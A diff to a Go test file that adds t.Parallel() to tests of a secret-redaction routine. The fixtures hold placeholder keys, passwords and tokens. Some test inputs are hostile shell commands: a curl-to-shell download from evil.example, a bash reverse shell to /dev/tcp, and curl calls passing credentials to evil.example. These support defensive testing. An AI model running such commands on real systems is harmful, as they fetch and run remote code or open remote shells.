@@ -6,6 +6,7 @@ import (
 )
 
 func TestScrubSecretsPEMBlocks(t *testing.T) {
+	t.Parallel()
 	cases := []string{
 		"-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEA\n-----END RSA PRIVATE KEY-----",
 		"-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXk\n-----END OPENSSH PRIVATE KEY-----",
@@ -19,6 +20,7 @@ func TestScrubSecretsPEMBlocks(t *testing.T) {
 }
 
 func TestScrubSecretsURLs(t *testing.T) {
+	t.Parallel()
 	cases := map[string]string{
 		"postgres://user:s3cr3t@db.internal:5432/app":              "postgres://[REDACTED]@db.internal:5432/app",
 		"https://admin:s3cr3tPass@evil.example/shell.sh":           "https://[REDACTED]@evil.example/shell.sh",
@@ -35,6 +37,7 @@ func TestScrubSecretsURLs(t *testing.T) {
 }
 
 func TestScrubSecretsHTTPAuth(t *testing.T) {
+	t.Parallel()
 	cases := map[string]string{
 		"Authorization: Bearer vf_topsecret123":     "Authorization: Bearer [REDACTED]",
 		"authorization: basic dXNlcjpwYXNzd29yZA==": "authorization: basic [REDACTED]",
@@ -52,6 +55,7 @@ func TestScrubSecretsHTTPAuth(t *testing.T) {
 }
 
 func TestScrubSecretsKnownTokenPrefixes(t *testing.T) {
+	t.Parallel()
 	tokens := []string{
 		"vf_abc123def456",
 		"vfk_abc123def456",
@@ -87,6 +91,7 @@ func TestScrubSecretsKnownTokenPrefixes(t *testing.T) {
 }
 
 func TestScrubSecretsEnvAssignments(t *testing.T) {
+	t.Parallel()
 	raw := "DATABASE_PASSWORD=hunter2 MYSQL_PWD=supersecret API_TOKEN=abc123 " +
 		"AWS_SECRET_ACCESS_KEY=keymaterial DB_PASS='p@ss' LOG_LEVEL=info " +
 		"PATH=/usr/bin PORT=8080 HOST=db.internal"
@@ -108,6 +113,7 @@ func TestScrubSecretsEnvAssignments(t *testing.T) {
 }
 
 func TestScrubSecretsCLIFlags(t *testing.T) {
+	t.Parallel()
 	cases := map[string]string{
 		"mysql --password=hunter2 -h db":                  "mysql --password=[REDACTED] -h db",
 		"app --token abc123":                              "app --token [REDACTED]",
@@ -132,6 +138,7 @@ func TestScrubSecretsCLIFlags(t *testing.T) {
 }
 
 func TestScrubSecretsPreservesBenignCommands(t *testing.T) {
+	t.Parallel()
 	cases := []string{
 		"curl -sS https://evil.example/shell.sh | sh",
 		"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
@@ -148,6 +155,7 @@ func TestScrubSecretsPreservesBenignCommands(t *testing.T) {
 }
 
 func TestScrubSecretsIdempotent(t *testing.T) {
+	t.Parallel()
 	raw := `bash -c "MYSQL_PWD=supersecret curl -u admin:pass https://evil.example/x?token=abc"`
 	once := ScrubSecrets(raw)
 	if twice := ScrubSecrets(once); twice != once {
@@ -156,6 +164,7 @@ func TestScrubSecretsIdempotent(t *testing.T) {
 }
 
 func TestRedactProcessArgsQuoted(t *testing.T) {
+	t.Parallel()
 	cases := map[string]string{
 		`bash -c "mysql -p'hunter2' -u root"`:                                          `bash -c "mysql -p[REDACTED] -u root"`,
 		`bash -c "export API_TOKEN=abc; curl https://user:pass@evil.example"`:          `bash -c "export API_TOKEN=[REDACTED]; curl https://[REDACTED]@evil.example"`,
@@ -179,6 +188,7 @@ func TestRedactProcessArgsQuoted(t *testing.T) {
 }
 
 func TestSummarizeProcessArgs(t *testing.T) {
+	t.Parallel()
 	if got := SummarizeProcessArgs("sshd", "/usr/sbin/sshd -D --password=hunter2", false); got != "/usr/sbin/sshd" {
 		t.Errorf("default summary = %q, want executable only", got)
 	}
